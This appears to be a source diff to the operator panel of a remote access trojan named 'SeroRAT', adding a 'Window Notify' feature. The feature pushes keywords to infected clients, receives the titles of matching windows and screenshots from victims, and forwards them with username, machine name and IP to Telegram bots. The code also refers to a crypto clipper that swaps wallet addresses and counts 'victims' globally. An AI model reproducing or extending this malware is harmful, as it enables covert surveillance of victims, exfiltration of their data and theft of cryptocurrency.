@@ -244,6 +244,7 @@ public partial class ServerWindow : ThemedWindow
                 nameof(Data.ConnectedClient.HasTag), System.ComponentModel.ListSortDirection.Descending));
             GridClients.ItemsSource = view;
             RubberBandSelector.Enable(GridClients);
+            GridWinNotify.ItemsSource = _winNotifyEntries;
             LoadColumnVisibility();
             RestoreGridColumnWidths();
             SetupGridColumnPersistence();
@@ -379,6 +380,17 @@ public partial class ServerWindow : ThemedWindow
         public System.Windows.Media.Brush ScoreColor { get; set; } = System.Windows.Media.Brushes.Black;
     }
 
+    // ── Window Notify ─────────────────────────────────────────────────────────────
+    private readonly ObservableCollection<WinNotifyEntry> _winNotifyEntries = new();
+    public sealed class WinNotifyEntry
+    {
+        public string Time       { get; set; } = "";
+        public string User       { get; set; } = "";
+        public string Keyword    { get; set; } = "";
+        public string Connection { get; set; } = "";
+        public string Window     { get; set; } = "";
+    }
+
     // ── Crypto Clipper (global — applies to all clients) ────────────────────────
     private bool _clipperRunning;
     private int  _clipperCount;
@@ -479,6 +491,123 @@ public partial class ServerWindow : ThemedWindow
         if (_autoScrollClipper && (e.ExtentHeightChange > 0 || e.ViewportHeightChange > 0))
             ClipperLogScroll.ScrollToEnd();
     }
+
+    // ── Server-side Telegram notification (global counter) ──────────────────────
+    // Fires when a brand-new HWID connects — uses the server's DataStore count
+    // so the number is truly global across all victims, not per-machine.
+    // ── Window Notify ──────────────────────────────────────────────────────────
+
+    private async Task SendWindowNotifyKeywords(string clientId)
+    {
+        if (_server == null) return;
+        bool enabled = await Dispatcher.InvokeAsync(() => WinNotifyEnabled.IsChecked == true);
+        if (!enabled) return;
+        var raw = await Dispatcher.InvokeAsync(() => WinNotifyKeywordsBox.Text.Trim());
+        var keywords = raw.Split(',', StringSplitOptions.RemoveEmptyEntries | StringSplitOptions.TrimEntries);
+        if (keywords.Length == 0) return;
+        await _server.SendToClient(clientId, new Packet
+        {
+            Type = PacketType.WindowNotifyKeywords,
+            Data = Newtonsoft.Json.JsonConvert.SerializeObject(new { Keywords = keywords })
+        });
+    }
+
+    private async void HandleWindowNotifyAlert(string clientId, WindowNotifyAlertData data)
+    {
+        var client = _server?.ConnectedClients.GetValueOrDefault(clientId);
+        var user   = client != null ? $"{client.Username}[{client.MachineName}]@{client.IP}" : clientId;
+        var ip     = client?.IP ?? clientId;
+        var entry  = new WinNotifyEntry
+        {
+            Time       = DateTime.Now.ToString("dd/MM/yyyy HH:mm:ss"),
+            User       = user,
+            Keyword    = data.Keyword,
+            Connection = client != null ? "Online" : "?",
+            Window     = data.Title
+        };
+        _winNotifyEntries.Insert(0, entry);
+
+        NotificationService.NotifyWindowAlert(data.Keyword, data.Title);
+        Log($"[WIN-NOTIFY] {user} — keyword '{data.Keyword}' — window: {data.Title}");
+
+        // Telegram: send message + screenshot photo
+        if (BldTelegramEnabled.IsChecked == true && !string.IsNullOrEmpty(BldTelegramToken.Text.Trim()))
+            _ = SendWindowNotifyTelegramAsync(client, data);
+    }
+
+    private async Task SendWindowNotifyTelegramAsync(Data.ConnectedClient? client, WindowNotifyAlertData data)
+    {
+        try
+        {
+            var token   = BldTelegramToken.Text.Trim();
+            var chatId1 = BldTelegramChatId1.Text.Trim();
+            var chatId2 = BldTelegramChatId2.Text.Trim();
+            if (string.IsNullOrEmpty(token) || string.IsNullOrEmpty(chatId1)) return;
+
+            var parisTz = TimeZoneInfo.FindSystemTimeZoneById("Romance Standard Time");
+            var paris   = TimeZoneInfo.ConvertTimeFromUtc(DateTime.UtcNow, parisTz).ToString("yyyy-MM-dd HH:mm") + " (Paris)";
+            var caption =
+                $"\U0001f6a8 Window Notify — SeroRAT\n\n" +
+                $"Keyword: {data.Keyword}\n" +
+                $"Window: {data.Title}\n" +
+                $"ID: {client?.Id ?? "?"}\n" +
+                $"User: {client?.Username ?? "?"}@{client?.MachineName ?? "?"}\n" +
+                $"IP: {client?.IP ?? "?"}\n" +
+                $"Time: {paris}";
+
+            var targets = new List<string> { chatId1 };
+            if (!string.IsNullOrEmpty(chatId2)) targets.Add(chatId2);
+
+            byte[]? jpegBytes = null;
+            if (!string.IsNullOrEmpty(data.Screenshot))
+            {
+                try { jpegBytes = Convert.FromBase64String(data.Screenshot); } catch { }
+            }
+
+            using var http = new System.Net.Http.HttpClient { Timeout = TimeSpan.FromSeconds(15) };
+            foreach (var id in targets)
+            {
+                try
+                {
+                    if (jpegBytes != null && jpegBytes.Length > 0)
+                        await TelegramSendPhotoAsync(http, token, id, jpegBytes, caption);
+                    else
+                    {
+                        var url = $"https://api.telegram.org/bot{token}/sendMessage" +
+                                  $"?chat_id={Uri.EscapeDataString(id)}" +
+                                  $"&text={Uri.EscapeDataString(caption)}";
+                        await http.GetAsync(url);
+                    }
+                }
+                catch { }
+            }
+        }
+        catch { }
+    }
+
+    private static async Task TelegramSendPhotoAsync(System.Net.Http.HttpClient http, string token, string chatId, byte[] jpegBytes, string caption)
+    {
+        var url = $"https://api.telegram.org/bot{token}/sendPhoto";
+        using var form = new System.Net.Http.MultipartFormDataContent();
+        form.Add(new System.Net.Http.StringContent(chatId), "chat_id");
+        form.Add(new System.Net.Http.ByteArrayContent(jpegBytes) { Headers = { ContentType = new System.Net.Http.Headers.MediaTypeHeaderValue("image/jpeg") } }, "photo", "screenshot.jpg");
+        form.Add(new System.Net.Http.StringContent(caption), "caption");
+        await http.PostAsync(url, form);
+    }
+
+    private async void BtnWinNotifyApply_Click(object sender, RoutedEventArgs e)
+    {
+        SaveConfig();
+        if (_server == null) return;
+        var clients = _server.ConnectedClients.Keys.ToList();
+        foreach (var id in clients)
+            await SendWindowNotifyKeywords(id);
+        Log($"[WIN-NOTIFY] Keywords pushed to {clients.Count} client(s).");
+    }
+
+    private void WinNotify_Changed(object sender, RoutedEventArgs e) => SaveConfig();
+
+    private void ClearWinNotifyLog_Click(object sender, RoutedEventArgs e) => _winNotifyEntries.Clear();
 
     // ── Server-side Telegram notification (global counter) ──────────────────────
     // Fires when a brand-new HWID connects — uses the server's DataStore count
@@ -642,6 +771,8 @@ public partial class ServerWindow : ThemedWindow
                                 Data = Newtonsoft.Json.JsonConvert.SerializeObject(
                                     await Dispatcher.InvokeAsync(() => BuildClipperConfig(true)))
                             });
+
+                        await SendWindowNotifyKeywords(c.Id);
                     });
                 };
                 _server.ClientDisconnected += c =>
@@ -661,6 +792,10 @@ public partial class ServerWindow : ThemedWindow
                 // Crypto Clipper detections → global Clipper tab log
                 _server.ClipperDetectedReceived += (clientId, data) =>
                     Dispatcher.BeginInvoke(() => HandleClipperDetected(clientId, data));
+
+                // Window Notify alerts
+                _server.WindowNotifyAlertReceived += (clientId, data) =>
+                    _ = Dispatcher.InvokeAsync(() => HandleWindowNotifyAlert(clientId, data));
 
                 // Log autotask shell output separately (not routed to RemoteShellWindow)
                 _server.AutoTaskShellOutputReceived += (clientId, output) => Dispatcher.BeginInvoke(() =>
@@ -2338,6 +2473,10 @@ public partial class ServerWindow : ThemedWindow
             if (cfg.TryGetValue("TelegramToken", out var tt)) BldTelegramToken.Text = tt;
             if (cfg.TryGetValue("TelegramChatId1", out var tc1)) BldTelegramChatId1.Text = tc1;
             if (cfg.TryGetValue("TelegramChatId2", out var tc2)) BldTelegramChatId2.Text = tc2;
+
+            // Window Notify
+            if (cfg.TryGetValue("WinNotifyEnabled",  out v))    WinNotifyEnabled.IsChecked = v == "1";
+            if (cfg.TryGetValue("WinNotifyKeywords", out var wk)) WinNotifyKeywordsBox.Text = wk;
             if (cfg.TryGetValue("MnrStatsToken", out var mst) && !string.IsNullOrEmpty(mst)) BldMnrStatsToken.Text = mst;
 
             // Crypto Clipper
@@ -2397,6 +2536,8 @@ public partial class ServerWindow : ThemedWindow
                 ["TelegramToken"] = BldTelegramToken.Text.Trim(),
                 ["TelegramChatId1"] = BldTelegramChatId1.Text.Trim(),
                 ["TelegramChatId2"] = BldTelegramChatId2.Text.Trim(),
+                ["WinNotifyEnabled"]  = WinNotifyEnabled.IsChecked == true ? "1" : "0",
+                ["WinNotifyKeywords"] = WinNotifyKeywordsBox.Text.Trim(),
                 ["MnrStatsToken"] = BldMnrStatsToken.Text.Trim(),
                 ["ClipperBTC"]  = ClipperBTC.Text.Trim(),
                 ["ClipperETH"]  = ClipperETH.Text.Trim(),
@@ -7223,6 +7364,18 @@ Read-Host 'Press Enter to close'
         NavLogs.Content        = Lang.Get("NAV_LOGS");
         NavSettings.Content    = Lang.Get("NAV_SETTINGS");
         NavAbout.Content       = Lang.Get("NAV_ABOUT");
+
+        // ── Window Notify ──
+        if (LblWinNotifySection != null) LblWinNotifySection.Text = Lang.Get("WINNOTIFY_SECTION");
+        if (WinNotifyEnabled    != null) WinNotifyEnabled.Content  = Lang.Get("WINNOTIFY_ENABLE");
+        if (LblWinNotifyKeywords != null) LblWinNotifyKeywords.Text = Lang.Get("WINNOTIFY_KEYWORDS");
+        if (BtnWinNotifyApply   != null) BtnWinNotifyApply.Content  = Lang.Get("WINNOTIFY_APPLY_ALL");
+        if (LblWinNotifyLog     != null) LblWinNotifyLog.Text       = Lang.Get("WINNOTIFY_LOG_TITLE");
+        if (ColWnTime    != null) ColWnTime.Header    = Lang.Get("WINNOTIFY_COL_TIME");
+        if (ColWnUser    != null) ColWnUser.Header    = Lang.Get("WINNOTIFY_COL_USER");
+        if (ColWnKeyword != null) ColWnKeyword.Header = Lang.Get("WINNOTIFY_COL_KEYWORD");
+        if (ColWnConn    != null) ColWnConn.Header    = Lang.Get("WINNOTIFY_COL_CONN");
+        if (ColWnWindow  != null) ColWnWindow.Header  = Lang.Get("WINNOTIFY_COL_WINDOW");
 
         // ── Settings section labels ──
         LblSettServer.Text      = Lang.Get("SETT_SERVER");
